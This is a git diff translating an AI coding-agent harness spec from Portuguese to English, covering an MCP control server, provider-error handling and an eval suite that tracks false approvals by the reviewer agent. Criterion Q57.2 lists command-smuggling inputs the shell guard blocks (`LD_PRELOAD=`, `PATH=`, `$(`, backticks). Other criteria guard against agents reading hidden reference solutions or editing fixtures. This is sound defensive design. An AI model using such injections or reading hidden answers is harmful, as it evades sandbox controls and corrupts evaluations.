+- **Proposal (delivered):** server outside the jail (A57) with `hx_start`/`hx_status`/`hx_wait`/`hx_report`/`hx_runs`/`hx_interrupt`; the run is a detached `hx run --run-id <id>` (A58, A59); [ADR-0025](../adr/ADR-0025-mcp-do-hx-como-plano-de-controle-assincrono-fora-do-jail.md).
+- **Files:** `src/mcp/control.ts`, `src/mcp/control-tools.ts`, `src/mcp/server.ts`, `src/orchestrator/machine.ts` (`opts.runId`), `src/cli.ts` (`--run-id`, `doctor`), `.mcp.json`
+- **Effort** M · **Risk** §12.2 · **P1** · **Implemented**
 
-| # | Critério | Como se verifica |
+| # | Criterion | How to verify |
 |---|---|---|
-| Q56.1 | `hx run --run-id <id>` grava o run com esse id; id inválido é recusado antes de qualquer efeito | `test/orchestrator/run-id.test.ts`; `test/cli.test.ts` "Q56.1" |
-| Q56.2 | `hx_start` devolve o runId em < 2 s com o run destacado; o run sobrevive à morte de quem o lançou e outra instância lê o fim | `test/mcp/control.test.ts` "Q56.2" (processo real, run falso) |
-| Q56.3 | `tools/list` expõe as 6 ferramentas (descrição em inglês, schema); ciclo `hx_start` → `hx_wait` → `hx_report` → `hx_runs` por JSON-RPC; argumento faltando vira `isError` | `test/mcp/server.test.ts` "Q56.3" |
-| Q56.4 | `hx_wait` volta no fim ou no prazo; `hx_report` só depois do fim; `hx_interrupt` dá `halted_user` e é idempotente | `test/mcp/control.test.ts` "Q56.4" |
-| Q56.5 | `hx_runs` acha runs do projeto e dos worktrees, com branch, mais novo primeiro | `test/mcp/control.test.ts` "Q56.5" |
-| Q56.6 | Pasta relativa ou sem git recusada; run que morre antes de começar devolve o motivo e não deixa pasta; tarefa com metacaracteres chega literal | `test/mcp/control.test.ts` "Q56.6" |
-| Q56.7 | `.mcp.json` roda o servidor fora do jail; `doctor` explica | `test/cli.test.ts` "Q56.7" e "hx doctor imprime a fiação" |
-| Q56.8 | Ponta a ponta com o `hx run` real: `hx_start` em ~100 ms, run com o id dado até `halted_llm_error` (chave inválida) | execução manual de 2026-10-05 (registrada no antigo HANDOFF; hoje em [Estado atual do hx](../concepts/estado-atual-do-hx.md)) |
-| Q56.9 | `bun run check` verde; CI verde no GitHub | `gh run list --branch feat/mcp-assincrono` |
+| Q56.1 | `hx run --run-id <id>` records the run with that id; an invalid id is refused before any effect | `test/orchestrator/run-id.test.ts`; `test/cli.test.ts` "Q56.1" |
+| Q56.2 | `hx_start` returns the runId in < 2 s with the run detached; the run survives the death of whoever launched it and another instance reads the end | `test/mcp/control.test.ts` "Q56.2" (real process, fake run) |
+| Q56.3 | `tools/list` exposes the 6 tools (description in English, schema); `hx_start` → `hx_wait` → `hx_report` → `hx_runs` cycle over JSON-RPC; a missing argument becomes `isError` | `test/mcp/server.test.ts` "Q56.3" |
+| Q56.4 | `hx_wait` returns at the end or at the deadline; `hx_report` only after the end; `hx_interrupt` gives `halted_user` and is idempotent | `test/mcp/control.test.ts` "Q56.4" |
+| Q56.5 | `hx_runs` finds runs of the project and of the worktrees, with branch, newest first | `test/mcp/control.test.ts` "Q56.5" |
+| Q56.6 | A relative folder or one without git refused; a run that dies before starting returns the reason and leaves no folder; a task with metacharacters arrives literally | `test/mcp/control.test.ts` "Q56.6" |
+| Q56.7 | `.mcp.json` runs the server outside the jail; `doctor` explains | `test/cli.test.ts` "Q56.7" and "hx doctor imprime a fiação" |
+| Q56.8 | End to end with the real `hx run`: `hx_start` in ~100 ms, run with the given id up to `halted_llm_error` (invalid key) | manual execution of 2026-10-05 (recorded in the old HANDOFF; today in [Current state of hx](../concepts/estado-atual-do-hx.md)) |
+| Q56.9 | `bun run check` green; CI green on GitHub | `gh run list --branch feat/mcp-assincrono` |
 
-### Onda 16 — lições dos runs reais do observatório
+### Wave 16 — lessons from the real observatório runs
 
-#### Q57 · Trabalho escrito não se perde no limite; comando e arquivos de rascunho
-- **Origem:** runs reais do projeto observatório (pasta de runs dele, 2026-10-04/05). F3c e F3d-1 terminaram `halted_max_iterations`/`halted_no_progress` depois de o implementador já ter escrito a maior parte do código, sem os portões rodarem; agentes rodaram `FORCE_COLOR=0 bun test` e receberam BLOCKED no strict; arquivos de depuração (ex.: um scratch.test.ts em test/, "arquivo temporário sem testes") chegaram a commits; o Sonnet 5 leu 30+ arquivos antes da primeira edição e bateu `exploration_limit`.
-- **Proposta (entregue):** (1) IMPLEMENT no limite com mudança no working tree vai aos portões (A61). (2) Atribuições `FORCE_COLOR`/`NO_COLOR`/`CI`/`TERM` antes de comando liberado (A62). (3) Revisor vê os arquivos novos e recusa os desnecessários; aviso `stray_file_suspect` (A63). (4) Escrita cedo: perfil e aviso de exploração em 8 (A64).
-- **Arquivos:** `src/workflows/implement.ts`, `src/tools/shell.ts`, `src/prompts/review.ts`, `src/orchestrator/handoff.ts`, `src/orchestrator/machine.ts` (`review`), `src/kernel/compaction.ts`, `.ai/agents/{main,implementer,reviewer}.md`, `config.toml`
-- **Esforço** P · **Risco** §12.2 · **P1** · **Implementado**
+#### Q57 · Written work is not lost at the limit; command and scratch files
+- **Origin:** real runs of the observatório project (its runs folder, 2026-10-04/05). F3c and F3d-1 ended `halted_max_iterations`/`halted_no_progress` after the implementer had already written most of the code, without the gates running; agents ran `FORCE_COLOR=0 bun test` and received BLOCKED in strict; debugging files (e.g. a scratch.test.ts in test/, "arquivo temporário sem testes") reached commits; Sonnet 5 read 30+ files before the first edit and hit `exploration_limit`.
+- **Proposal (delivered):** (1) IMPLEMENT at the limit with a change in the working tree goes to the gates (A61). (2) `FORCE_COLOR`/`NO_COLOR`/`CI`/`TERM` assignments before an allowed command (A62). (3) The reviewer sees the new files and rejects the unnecessary ones; warning `stray_file_suspect` (A63). (4) Write early: profile and exploration warning at 8 (A64).
+- **Files:** `src/workflows/implement.ts`, `src/tools/shell.ts`, `src/prompts/review.ts`, `src/orchestrator/handoff.ts`, `src/orchestrator/machine.ts` (`review`), `src/kernel/compaction.ts`, `.ai/agents/{main,implementer,reviewer}.md`, `config.toml`
+- **Effort** P · **Risk** §12.2 · **P1** · **Implemented**
 
-| # | Critério | Como se verifica |
+| # | Criterion | How to verify |
 |---|---|---|
-| Q57.1 | IMPLEMENT parado por `max_iterations`/`exploration_limit` com diff novo roda os portões: verde → REVIEW com `implement_limit_salvaged`, vermelho → CORRECT; sem diff novo, git falhando ou `repetition_limit` → `halted_no_progress` sem portões | `test/workflows/runner.test.ts` "Q57.1a–e" (agente falso); `test/orchestrator/e2e-fake-llm.test.ts` "Q57.1" (LLM roteirizado, repo git real) |
-| Q57.2 | No strict, `FORCE_COLOR`/`NO_COLOR`/`CI`/`TERM` com valor simples prefixam comando liberado; `PATH=`, `LD_PRELOAD=`, `$(`/crase, valor com `/` ou `:` ou > 32 caracteres, minúsculas, atribuição sozinha e comando não liberado seguem BLOCKED | `test/tools/shell.test.ts` "Q57.2" |
-| Q57.3 | O pedido ao revisor traz `## New untracked files` com os arquivos novos; o perfil do revisor (inglês) manda recusar os desnecessários e o do implementador/main manda apagá-los; o VALIDATE emite `stray_file_suspect` uma vez por arquivo suspeito | `test/prompts/review.test.ts` "Q57.3"; `test/workflows/runner.test.ts` "Q57.3"; `test/orchestrator/e2e-fake-llm.test.ts` "Q57.3"; `test/subagents/profiles.test.ts` "Q57.3" |
-| Q57.4 | `main` e `implementer` (inglês) pedem a primeira edição depois de ler só o que a tarefa aponta; `exploration_nudge_after` padrão 8 (era 12), `exploration_stop_after` 20 | `test/subagents/profiles.test.ts` "Q57.4"; `test/kernel/loop.test.ts` e `test/config.test.ts` (defaults) |
-| Q57.5 | Q57 com A61–A64 na §4.1, riscos na §12.2 e o HANDOFF atualizado | `bun src/cli.ts wiki lint` sem erro |
-| Q57.6 | `bun run check` verde; CI verde no GitHub | `gh run list --branch feat/melhorias-f3c` |
-### Onda 17 — streaming recusado pelo provedor
+| Q57.1 | IMPLEMENT stopped by `max_iterations`/`exploration_limit` with a new diff runs the gates: green → REVIEW with `implement_limit_salvaged`, red → CORRECT; without a new diff, with git failing or `repetition_limit` → `halted_no_progress` without gates | `test/workflows/runner.test.ts` "Q57.1a–e" (fake agent); `test/orchestrator/e2e-fake-llm.test.ts` "Q57.1" (scripted LLM, real git repo) |
+| Q57.2 | In strict, `FORCE_COLOR`/`NO_COLOR`/`CI`/`TERM` with a simple value prefix an allowed command; `PATH=`, `LD_PRELOAD=`, `$(`/backtick, a value with `/` or `:` or > 32 characters, lowercase, an assignment alone and a non-allowed command stay BLOCKED | `test/tools/shell.test.ts` "Q57.2" |
+| Q57.3 | The request to the reviewer carries `## New untracked files` with the new files; the reviewer's profile (English) says to reject the unnecessary ones and the implementer's/main's says to delete them; VALIDATE emits `stray_file_suspect` once per suspect file | `test/prompts/review.test.ts` "Q57.3"; `test/workflows/runner.test.ts` "Q57.3"; `test/orchestrator/e2e-fake-llm.test.ts` "Q57.3"; `test/subagents/profiles.test.ts` "Q57.3" |
+| Q57.4 | `main` and `implementer` (English) ask for the first edit after reading only what the task points to; `exploration_nudge_after` default 8 (was 12), `exploration_stop_after` 20 | `test/subagents/profiles.test.ts` "Q57.4"; `test/kernel/loop.test.ts` and `test/config.test.ts` (defaults) |
+| Q57.5 | Q57 with A61–A64 in §4.1, risks in §12.2 and the HANDOFF updated | `bun src/cli.ts wiki lint` without error |
+| Q57.6 | `bun run check` green; CI green on GitHub | `gh run list --branch feat/melhorias-f3c` |
+### Wave 17 — streaming refused by the provider
 
-#### Q58 · 400 de `stream_options` não derruba a delegação
-- **Origem:** run `20261006T003651-79e48c` (observatório F3e, 2026-10-05): `delegate` ao researcher (`gpt-oss-120b-medium`) morreu com `HTTP 400 … stream_options can only be set if stream is true`, sem cair na cadeia `gpt-oss-120b-medium → claude-haiku-4-5-20251001`.
-- **Proposta (entregue):** A67.
-- **Arquivos:** `src/kernel/llm.ts`, `test/kernel/llm.test.ts`
-- **Esforço** P · **Risco** a detecção é por texto da mensagem do provedor (§12.2) · **P1** · **Implementado**
+#### Q58 · The `stream_options` 400 does not bring down the delegation
+- **Origin:** run `20261006T003651-79e48c` (observatório F3e, 2026-10-05): a `delegate` to the researcher (`gpt-oss-120b-medium`) died with `HTTP 400 … stream_options can only be set if stream is true`, without falling into the `gpt-oss-120b-medium → claude-haiku-4-5-20251001` chain.
+- **Proposal (delivered):** A67.
+- **Files:** `src/kernel/llm.ts`, `test/kernel/llm.test.ts`
+- **Effort** P · **Risk** detection is by the text of the provider's message (§12.2) · **P1** · **Implemented**
 
-| # | Critério | Como se verifica |
+| # | Criterion | How to verify |
 |---|---|---|
-| Q58.1 | Com o 400 de `stream_options`, o mesmo modelo é chamado de novo sem `stream`/`stream_options`; quem pediu stream recebe o texto inteiro; a próxima chamada ao modelo já vai sem stream | `test/kernel/llm.test.ts` "stream recusado pelo provedor" |
-| Q58.2 | Se o modelo falha também sem stream, a chamada cai na cadeia de fallback | `test/kernel/llm.test.ts` "…cai na cadeia de fallback" |
-| Q58.3 | `bun run check` verde; CI verde no GitHub | `gh run list --branch fix/stream-options-gpt-oss` |
-### Onda 18 — suíte de eval com tarefas reais do observatório
+| Q58.1 | With the `stream_options` 400, the same model is called again without `stream`/`stream_options`; whoever asked for a stream receives the whole text; the next call to the model already goes without stream | `test/kernel/llm.test.ts` "stream recusado pelo provedor" |
+| Q58.2 | If the model also fails without stream, the call falls into the fallback chain | `test/kernel/llm.test.ts` "…cai na cadeia de fallback" |
+| Q58.3 | `bun run check` green; CI green on GitHub | `gh run list --branch fix/stream-options-gpt-oss` |
+### Wave 18 — eval suite with real observatório tasks
 
-#### Q59 · Suíte `observatorio`: casos reais empacotados e aprovação falsa medida por tentativa
-- **Origem:** pedido do operador (2026-10-05): o caso 08 da smoke teve 3 tentativas `completed` com o revisor aprovando e o oráculo reprovando (§8.1, M2); no mesmo dia, o os-study-planner deixou de ser o projeto de teste do hx. Escopo final: congelar a smoke, construir 3–4 casos a partir de tarefas reais do observatório com o histórico delas e medir a aprovação falsa por tentativa.
-- **Proposta (entregue):** (1) `reviewApproved`/`falseApproval` por tentativa e `falseApprovals` no resumo; run, diff e oráculo arquivados (A71). (2) Caso empacotado `repo/` + `oracle/` + `reference/` + `origin` (A72) e `--check-oracles` que também exige passe na referência. (3) Três casos — `01-runs-reais` (F1b), `02-api-de-runs` (F2), `03-payload-api` (F3d-3, API) — com oráculo pelo contrato (A73, A74). (4) `hx eval` volta a rodar o agente real sob a trava da Q48 (A70). (5) Testes do hx que dependem do checkout do os-study-planner pulam com o motivo no nome.
-- **Arquivos:** `src/eval/{agent,runner,summary,suite,types,workspace}.ts`, `src/cli-commands/eval.ts`, `evals/observatorio/**`, `evals/.gitignore`, `bunfig.toml`, `test/eval/{observatorio,runner,summary,oracle-failures,cases,oracles}.test.ts`, `test/eval/oracle-helpers.ts`, `evals/baselines/baseline-observatorio-50b2f1b.json`
-- **Esforço** M · **Risco** §12.2 · **P1** · **Implementado**
+#### Q59 · `observatorio` suite: packaged real cases and false approval measured per attempt
+- **Origin:** operator's request (2026-10-05): case 08 of the smoke suite had 3 `completed` attempts with the reviewer approving and the oracle failing (§8.1, M2); the same day, os-study-planner stopped being hx's test project. Final scope: freeze the smoke suite, build 3–4 cases from real observatório tasks with their history and measure false approval per attempt.
+- **Proposal (delivered):** (1) `reviewApproved`/`falseApproval` per attempt and `falseApprovals` in the summary; run, diff and oracle archived (A71). (2) Packaged case `repo/` + `oracle/` + `reference/` + `origin` (A72) and `--check-oracles` that also requires a pass on the reference. (3) Three cases — `01-runs-reais` (F1b), `02-api-de-runs` (F2), `03-payload-api` (F3d-3, API) — with an oracle by contract (A73, A74). (4) `hx eval` runs the real agent again under Q48's lock (A70). (5) hx tests that depend on the os-study-planner checkout skip with the reason in the name.
+- **Files:** `src/eval/{agent,runner,summary,suite,types,workspace}.ts`, `src/cli-commands/eval.ts`, `evals/observatorio/**`, `evals/.gitignore`, `bunfig.toml`, `test/eval/{observatorio,runner,summary,oracle-failures,cases,oracles}.test.ts`, `test/eval/oracle-helpers.ts`, `evals/baselines/baseline-observatorio-50b2f1b.json`
+- **Effort** M · **Risk** §12.2 · **P1** · **Implemented**
 
-| # | Critério | Como se verifica |
+| # | Criterion | How to verify |
 |---|---|---|
-| Q59.1 | Suíte `observatorio` com 3 casos; cada oráculo falha na árvore inicial (pelos testes ocultos) e passa com a referência; solução parcial e fixture editada são reprovadas | `bun src/cli.ts eval observatorio --check-oracles`; `test/eval/observatorio.test.ts` |
-| Q59.2 | Primeiro baseline da suíte gravado; suíte smoke e baselines antigos intactos | `evals/baselines/baseline-observatorio-50b2f1b.json`; `git diff main -- evals/smoke evals/baselines/baseline-df34c2d.json evals/baselines/baseline-f05ae73.json` vazio |
-| Q59.3 | Toda tentativa registra o veredito do revisor e a aprovação falsa; o resumo as conta | `test/eval/runner.test.ts` "Q59/M2"; `test/eval/summary.test.ts` "Q59/M2"; campo `falseApproval` no baseline |
-| Q59.4 | Sem o checkout do os-study-planner, os testes da smoke pulam com o motivo, sem falhar | `HX_EVAL_REPOS=/tmp/sem-repos bun test test/eval` → 0 falhas, nome do bloco com "[pulado: checkout do os-study-planner ausente …]" |
-| Q59.5 | `hx eval` com o agente real roda sob a trava da Q48 | `test/eval/runner.test.ts` "Q59/A70"; baseline com tokens > 0 |
-| Q59.6 | Q59 com A70–A74, §8.2, `evals/README.md` e HANDOFF atualizados | `bun src/cli.ts wiki lint` sem erro |
-| Q59.7 | `bun run check` verde; CI verde no GitHub | `gh run list --branch feat/eval-observatorio` |
+| Q59.1 | `observatorio` suite with 3 cases; each oracle fails on the initial tree (through the hidden tests) and passes with the reference; a partial solution and an edited fixture are failed | `bun src/cli.ts eval observatorio --check-oracles`; `test/eval/observatorio.test.ts` |
+| Q59.2 | The suite's first baseline recorded; smoke suite and old baselines intact | `evals/baselines/baseline-observatorio-50b2f1b.json`; `git diff main -- evals/smoke evals/baselines/baseline-df34c2d.json evals/baselines/baseline-f05ae73.json` empty |
+| Q59.3 | Every attempt records the reviewer's verdict and the false approval; the summary counts them | `test/eval/runner.test.ts` "Q59/M2"; `test/eval/summary.test.ts` "Q59/M2"; field `falseApproval` in the baseline |
+| Q59.4 | Without the os-study-planner checkout, the smoke tests skip with the reason, without failing | `HX_EVAL_REPOS=/tmp/sem-repos bun test test/eval` → 0 failures, block name with "[pulado: checkout do os-study-planner ausente …]" |
+| Q59.5 | `hx eval` with the real agent runs under Q48's lock | `test/eval/runner.test.ts` "Q59/A70"; baseline with tokens > 0 |
+| Q59.6 | Q59 with A70–A74, §8.2, `evals/README.md` and HANDOFF updated | `bun src/cli.ts wiki lint` without error |
+| Q59.7 | `bun run check` green; CI green on GitHub | `gh run list --branch feat/eval-observatorio` |
 
-### Onda 19 — cota esgotada não é repedida
+### Wave 19 — exhausted quota is not requested again
 
-#### Q60 · 429 de cota esgotada fica lembrado como o `model_not_found`
-- **Origem:** baseline da Q59 (2026-10-05): com a conta do Codex sem cota, o proxy devolvia 429 `usage_limit_reached` para `gpt-5.6-terra` e o revisor caía no `claude-sonnet-5` depois de repedir o primário em toda chamada.
-- **Proposta (entregue):** A75.
-- **Arquivos:** `src/kernel/llm.ts`, `test/kernel/llm-medicao.test.ts`
-- **Esforço** P · **Risco** a detecção é por texto da mensagem do provedor (§12.2) · **P2** · **Implementado**
+#### Q60 · An exhausted-quota 429 is remembered like `model_not_found`
+- **Origin:** Q59's baseline (2026-10-05): with the Codex account out of quota, the proxy returned 429 `usage_limit_reached` for `gpt-5.6-terra` and the reviewer fell to `claude-sonnet-5` after requesting the primary again on every call.
+- **Proposal (delivered):** A75.
+- **Files:** `src/kernel/llm.ts`, `test/kernel/llm-medicao.test.ts`
+- **Effort** P · **Risk** detection is by the text of the provider's message (§12.2) · **P2** · **Implemented**
 
-| # | Critério | Como se verifica |
+| # | Criterion | How to verify |
 |---|---|---|
-| Q60.1 | Depois de um 429 de cota esgotada, as chamadas seguintes vão direto ao fallback por 15 min; passado o prazo, o modelo primário volta a ser pedido | `test/kernel/llm-medicao.test.ts` "Q60: 429 de cota esgotada…" |
-| Q60.2 | Um 429 comum (rate limit) cai no fallback só naquela chamada; a seguinte pede o primário de novo | `test/kernel/llm-medicao.test.ts` "Q60: 429 de rate limit…" |
-| Q60.3 | `bun run check` verde; CI verde no GitHub | `gh run list --branch worktree-quota-429` (run 37400568310) |
+| Q60.1 | After an exhausted-quota 429, the following calls go straight to the fallback for 15 min; once the period is over, the primary model is requested again | `test/kernel/llm-medicao.test.ts` "Q60: 429 de cota esgotada…" |
+| Q60.2 | An ordinary 429 (rate limit) falls to the fallback only on that call; the next one asks for the primary again | `test/kernel/llm-medicao.test.ts` "Q60: 429 de rate limit…" |
+| Q60.3 | `bun run check` green; CI green on GitHub | `gh run list --branch worktree-quota-429` (run 37400568310) |
 
-### Onda 20 — suíte observatorio ampliada e pendências medidas
+### Wave 20 — expanded observatorio suite and measured pending items
 
-#### Q61 · Seis casos, portão que vê teste vermelho, revisor que sempre dá veredito
-- **Origem:** riscos da Q59 (§9): suíte no teto (3 casos, k=1), revisor sem veredito no caso 03, solução escondida legível com backend local.
-- **Proposta (entregue):** A76–A79.
-- **Arquivos:** `evals/observatorio/{04-evals-api,05-agregados-alertas,06-proxy}/`, `evals/observatorio/lib.sh`, `evals/README.md`, `src/eval/runner.ts`, `src/kernel/loop.ts`, `src/subagents/profiles.ts`, `.ai/agents/reviewer.md`, testes em `test/eval/` e `test/kernel/loop.test.ts`
-- **Esforço** M · **Risco** oráculos novos injustos (A73) → cada um prova falha no início, passe na referência e reprova uma solução parcial · **P1** · **Implementado, exceto Q61.5** — o baseline k=3 parou em 7 de 18 tentativas (7 PASS: 01 e 02 inteiros e 03 #1, todas com `claude-sonnet-5-5` como main) porque o CLIProxy tirou o `claude-sonnet-5-5` do catálogo em 2026-10-06; com o fallback `claude-sonnet-5` o baseline misturaria dois modelos. Retoma quando o modelo voltar
+#### Q61 · Six cases, a gate that sees a red test, a reviewer that always gives a verdict
+- **Origin:** risks of Q59 (§9): suite at the ceiling (3 cases, k=1), reviewer without a verdict in case 03, hidden solution readable with the local backend.
+- **Proposal (delivered):** A76–A79.
+- **Files:** `evals/observatorio/{04-evals-api,05-agregados-alertas,06-proxy}/`, `evals/observatorio/lib.sh`, `evals/README.md`, `src/eval/runner.ts`, `src/kernel/loop.ts`, `src/subagents/profiles.ts`, `.ai/agents/reviewer.md`, tests in `test/eval/` and `test/kernel/loop.test.ts`
+- **Effort** M · **Risk** unfair new oracles (A73) → each one proves failure at the start, pass on the reference and fails a partial solution · **P1** · **Implemented, except Q61.5** — the k=3 baseline stopped at 7 of 18 attempts (7 PASS: 01 and 02 complete and 03 #1, all with `claude-sonnet-5-5` as main) because CLIProxy removed `claude-sonnet-5-5` from the catalog on 2026-10-06; with the `claude-sonnet-5` fallback the baseline would mix two models. Resumes when the model comes back
 
-| # | Critério | Como se verifica |
+| # | Criterion | How to verify |
 |---|---|---|
-| Q61.1 | Seis casos; cada oráculo falha na árvore inicial e passa na referência com todos os testes da sala verdes | `bun src/cli.ts eval observatorio --check-oracles`; `test/eval/observatorio.test.ts` |
-| Q61.2 | Teste vermelho do agente reprova o portão mesmo com verdes acima do mínimo | `test/eval/observatorio.test.ts` "Q61: teste vermelho…" |
-| Q61.3 | No limite de iterações o revisor recebe um turno final sem ferramentas e devolve o veredito; perfil sem a marca segue saindo por `max_iterations` | `test/kernel/loop.test.ts` "Q61" |
-| Q61.4 | Caso com `reference/` não roda com backend `local`; com o jail roda | `test/eval/oracle-failures.test.ts` "Q61" |
-| Q61.5 | Baseline novo da suíte com k=3 gravado (**feito**: Baseline k=3 gravado (2026-10-08): `evals/baselines/baseline-observatorio-ff451f3.json` — 6 casos × 3 = 18 tentativas válidas, pass@1 55,6% (10 passes, 9 limpos), passK 2/6, **6 falsas aprovações** do revisor, US$ 9,70 (US$ 0,97 por resolvido), cache 86,4%, 3 falhas de classe `agent`. Referência "antes" dos perfis novos (`4f87aef`)) | `evals/baselines/baseline-observatorio-<sha>.json` (§8.2) |
-| Q61.6 | `bun run check` verde; CI verde no GitHub | `gh run list --branch worktree-evals-ampliar` |
+| Q61.1 | Six cases; each oracle fails on the initial tree and passes on the reference with all of the room's tests green | `bun src/cli.ts eval observatorio --check-oracles`; `test/eval/observatorio.test.ts` |
+| Q61.2 | A red test from the agent fails the gate even with green tests above the minimum | `test/eval/observatorio.test.ts` "Q61: teste vermelho…" |
+| Q61.3 | At the iteration limit the reviewer receives a final turn without tools and returns the verdict; a profile without the mark keeps exiting through `max_iterations` | `test/kernel/loop.test.ts` "Q61" |
+| Q61.4 | A case with `reference/` does not run with the `local` backend; with the jail it runs | `test/eval/oracle-failures.test.ts` "Q61" |
+| Q61.5 | New baseline of the suite with k=3 recorded (**done**: k=3 baseline recorded (2026-10-08): `evals/baselines/baseline-observatorio-ff451f3.json` — 6 cases × 3 = 18 valid attempts, pass@1 55.6% (10 passes, 9 clean), passK 2/6, **6 false approvals** by the reviewer, US$ 9.70 (US$ 0.97 per solved), cache 86.4%, 3 failures of class `agent`. "Before" reference for the new profiles (`4f87aef`)) | `evals/baselines/baseline-observatorio-<sha>.json` (§8.2) |
+| Q61.6 | `bun run check` green; CI green on GitHub | `gh run list --branch worktree-evals-ampliar` |
 
-#### Q62 · Pendências condicionadas medidas com dado real
-- **Origem:** pedido do operador (2026-10-06) de resolver as pendências da SPEC-0013.
-- **Proposta (entregue):** A80. Nenhum gatilho disparou; os itens fechados levam o marcador **Fechado com dado (Q62)** e a §11 traz os números.
-- **Arquivos:** esta spec, `evals/tools/gatilhos-q62/`
-- **Esforço** P · **Risco** a amostra é de um operador e de três projetos · **P2** · **Implementado**
+#### Q62 · Conditioned pending items measured with real data
+- **Origin:** operator's request (2026-10-06) to resolve SPEC-0013's pending items.
+- **Proposal (delivered):** A80. No trigger fired; the closed items carry the marker **Closed with data (Q62)** and §11 has the numbers.
+- **Files:** this spec, `evals/tools/gatilhos-q62/`
+- **Effort** P · **Risk** the sample is from one operator and three projects · **P2** · **Implemented**
 
-| # | Critério | Como se verifica |
+| # | Criterion | How to verify |
 |---|---|---|
-| Q62.1 | Cada item condicionado com número medido, amostra e veredito | §11 e A80 |
-| Q62.2 | Números reproduzíveis | `python3 evals/tools/gatilhos-q62/medir.py` (edit_file ERROR combinado 1,47%) |
+| Q62.1 | Each conditioned item with a measured number, sample and verdict | §11 and A80 |
+| Q62.2 | Reproducible numbers | `python3 evals/tools/gatilhos-q62/medir.py` (combined edit_file ERROR 1.47%) |
 
-## 7. Ondas e trilhas
+## 7. Waves and tracks
 
-Regras: cada trilha é uma tarefa de subagente em worktree próprio (ADR-0014), no
-formato TAREFA.md, com os critérios `Qnn.k` herdados. Trilhas de uma onda não
-compartilham arquivos; dentro da trilha a ordem é sequencial; toda trilha fecha com
-`bun run check`. Arquivos de teste seguem o arquivo-fonte da trilha. "→ depois de Tn"
-indica merge ordenado dentro da onda (dependência de interface, não de arquivo).
+Rules: each track is a subagent task in its own worktree (ADR-0014), in the
+TAREFA.md format, with the inherited `Qnn.k` criteria. Tracks of a wave do not
+share files; within a track the order is sequential; every track closes with
+`bun run check`. Test files follow the track's source file. "→ after Tn"
+indicates an ordered merge within the wave (an interface dependency, not a file one).
 
-### Onda 1 — P0: verdade, segurança, custo e falhas
+### Wave 1 — P0: truth, security, cost and failures
 
-| Trilha | Itens (ordem) | Arquivos exclusivos |
+| Track | Items (order) | Exclusive files |
 |---|---|---|
-| W1-T1 **dona do loop** | Q03 (loop + `effect`) → Q09 (os 2 emits) | `src/kernel/loop.ts`, `src/tools/registry.ts`; testes `test/kernel/loop.test.ts`, `test/tools/registry.test.ts` |
-| W1-T2 workflow | Q01 → Q02 → Q08 | `src/workflows/implement.ts`, `src/workflows/runner.ts`, `src/workflows/types.ts`, `src/orchestrator/machine.ts`, `src/kernel/runners.ts`, `src/kernel/preflight.ts` (novo); testes `test/workflows/*`, `test/orchestrator/*`, `test/kernel/preflight.test.ts` |
-| W1-T3 shell/ops | Q04 → Q05 → Q03 (`effect` do `run_command`, → depois de W1-T1) | `src/tools/shell.ts`, `src/operations/local.ts`, `src/operations/jail.ts`, `src/operations/container.ts`; testes `test/tools/shell.test.ts`, `test/operations/*` |
-| W1-T4 llm/custo | Q07 → Q06 | `src/kernel/llm.ts`, `src/kernel/models.ts`, `src/kernel/budget.ts`, `src/cli-commands/init.ts`, `src/cli.ts`, `docs/adr/ADR-0011-*.md`; testes `test/kernel/{llm,fallback,models,budget}.test.ts`, `test/cli.test.ts`, `test/cli-commands/init.test.ts` |
-| W1-T5 redação | Q09 (núcleo) | `src/kernel/events.ts`, `src/kernel/redact.ts` (novo), `src/observability/langfuse.ts`, `src/workers/runner.ts`; testes `test/kernel/events*.test.ts`, `test/observability/*`, `test/workers/runner.test.ts` |
+| W1-T1 **owner of the loop** | Q03 (loop + `effect`) → Q09 (the 2 emits) | `src/kernel/loop.ts`, `src/tools/registry.ts`; tests `test/kernel/loop.test.ts`, `test/tools/registry.test.ts` |
+| W1-T2 workflow | Q01 → Q02 → Q08 | `src/workflows/implement.ts`, `src/workflows/runner.ts`, `src/workflows/types.ts`, `src/orchestrator/machine.ts`, `src/kernel/runners.ts`, `src/kernel/preflight.ts` (new); tests `test/workflows/*`, `test/orchestrator/*`, `test/kernel/preflight.test.ts` |
+| W1-T3 shell/ops | Q04 → Q05 → Q03 (`run_command`'s `effect`, → after W1-T1) | `src/tools/shell.ts`, `src/operations/local.ts`, `src/operations/jail.ts`, `src/operations/container.ts`; tests `test/tools/shell.test.ts`, `test/operations/*` |
+| W1-T4 llm/cost | Q07 → Q06 | `src/kernel/llm.ts`, `src/kernel/models.ts`, `src/kernel/budget.ts`, `src/cli-commands/init.ts`, `src/cli.ts`, `docs/adr/ADR-0011-*.md`; tests `test/kernel/{llm,fallback,models,budget}.test.ts`, `test/cli.test.ts`, `test/cli-commands/init.test.ts` |
+| W1-T5 redaction | Q09 (core) | `src/kernel/events.ts`, `src/kernel/redact.ts` (new), `src/observability/langfuse.ts`, `src/workers/runner.ts`; tests `test/kernel/events*.test.ts`, `test/observability/*`, `test/workers/runner.test.ts` |
 
-**Critério de saída da onda 1:** (1) todos os critérios Q01–Q09 verdes por teste;
-(2) `bun run check` verde no `main` após os 5 merges; (3) um `hx run` real no
-os-study-planner (com CLIProxy autenticado — operação do operador) tem
-`spend.usdEquivalent > 0`, `jq 'select(.input)' events.jsonl` vazio, e com o proxy
-derrubado o report traz `failureClass = provider`; (4) a emenda ao ADR-0011 está
-mergeada. Sem (3) por falta de proxy, a onda fecha com e2e de LLM falso e (3) vira
-pré-condição da onda 2.
+**Exit criterion of wave 1:** (1) all criteria Q01–Q09 green by test;
+(2) `bun run check` green on `main` after the 5 merges; (3) a real `hx run` on
+os-study-planner (with an authenticated CLIProxy — an operator operation) has
+`spend.usdEquivalent > 0`, `jq 'select(.input)' events.jsonl` empty, and with the proxy
+brought down the report carries `failureClass = provider`; (4) the amendment to ADR-0011 is
+merged. Without (3) for lack of a proxy, the wave closes with a fake-LLM e2e and (3) becomes
+a precondition of wave 2.
 
-### Onda 2 — medir
+### Wave 2 — measure
 
-| Trilha | Itens | Arquivos exclusivos |
+| Track | Items | Exclusive files |
 |---|---|---|
-| W2-T1 eval | Q11 | `src/eval/*` (novo), `src/cli-commands/eval.ts` (novo), `evals/` (novo), `evals/baselines/` (novo); testes `test/eval/*` |
-| W2-T2 llm/cache | Q12 → Q13 | `src/kernel/llm.ts`, `src/kernel/tape.ts` (novo), `src/kernel/budget.ts`; testes `test/kernel/{llm,tape,budget}.test.ts`, e o teste-snapshot Q12.2 em `test/kernel/prefix.test.ts` (novo — não toca `loop.test.ts`) |
